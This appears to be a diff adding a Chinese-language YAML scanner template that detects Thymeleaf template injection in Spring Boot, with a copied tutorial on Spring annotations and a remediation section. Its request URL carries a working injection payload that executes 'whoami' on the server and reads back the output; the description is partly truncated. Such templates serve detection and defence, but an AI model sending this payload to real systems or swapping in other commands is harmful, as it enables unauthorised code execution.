@@ -1,0 +1,156 @@
+Id:
+VulnIde: 'vuln-Tss-0013-2'
+Name: 'Spring Boot Thymeleaf 模板注入'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/pathlang=__$%7bnew%20java.util.Scanner(T(java.lang.Runtime).getRuntime().exec(%22whoami%22).getInputStream()).next()%7d__::.x'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      nt authority
+      desktop-
+      administrator
+      nt authority\
+      authority\system
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】一、漏洞简介
+
+  Thymeleaf是用于Web和独立环境的现代服务器端Java模板引擎。类似与python
+
+  web开发中的jinja模板引擎。顺便说一句，Thymeleaf是spring boot的推荐引擎
+
+  二、漏洞影响
+
+  三、复现过程
+
+  0x01 基础知识
+
+  Spring Boot 本身就 Spring MVC 的简化版本。是在 Spring MVC
+
+  的基础上实现了自动配置，简化了开发人员开发过程。Spring MVC 是通过一个叫
+
+  DispatcherServlet 前端控制器的来拦截请求的。而在 Spring Boot 中
+
+  使用自动配置把 DispatcherServlet 前端控制器自动配置到框架中。
+
+  例如，我们来解析 /users 这个请求
+
+
+
+
+
+  DispatcherServlet 前端控制器拦截请求 /users 
+
+  servlet 决定使用哪个 handler 处理 
+
+  Spring 检测哪个控制器匹配 /users，Spring 从 
+
+  @RquestMapping 
+
+
+
+  中查找出需要的信息 
+
+  Spring 找到正确的 Controller 方法后，开始执行 Controller 方法 
+
+  返回 users 对象列表 
+
+  根据与客户端交互需要返回 Json 或者 Xml 格式 
+
+  spring boot 相关注解
+
+  @Controller 
+
+  处理 Http 请求 
+
+  @RestController 
+
+
+
+  @Controller 
+
+  的衍生注解 
+
+  @RequestMapping 
+
+  路由请求 可以设置各种操作方法 
+
+  @GetMapping 
+
+  GET 方法的路由 
+
+  @PostMapping 
+
+  POST 方法的路由 
+
+  @PutMapping 
+
+  PUT 方法的路由 
+
+  @DeleteMapping 
+
+  DELETE 方法的路由 
+
+  @PathVariable 
+
+  处理请求 url 路径中的参数 /user/{id} 
+
+  @RequestParam 
+
+  处理问号后面的参数 
+
+  @RequestBody 
+
+  请求参数以json格式提交 
+
+  @ResponseBody 
+
+  返回 json 格式 
+
+  Controller注解
+
+  @Controller 
+
+  一般应用在有返回界面的应用场景下.例如，管理后台使用了 
+
+  thymeleaf 作为模板开发，需要从后台直接返回 Model
+
+  对象到前台，那么这时候就需要使用 
+
+  @Controller 
+
+  来注解。 
+
+  RequestMapping注解
+
+  用来将一个controller添加至路由中
+
+  0x02 环境配置
+
+  https://github.com/veracode-research/spring-view-manipulat
+  【判定依据】载荷里执行的是 `whoami` 输出（Windows 账户名），响应体出现其输出特征即判定——命令执行结果回显是硬证据。
+  【已知边界】回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；目标禁用该命令/无回显时应改用反连（oob）类模版。
+  【语料来源】xsssql（xsssql/aid-1026）
+Solution: |-
+  禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://docs.spring.io/spring/docs/current/spring-framework-reference/web.html#mvc-ann-return-types'
+PocType: yaml
+PocNum: 1
+Hash: ""
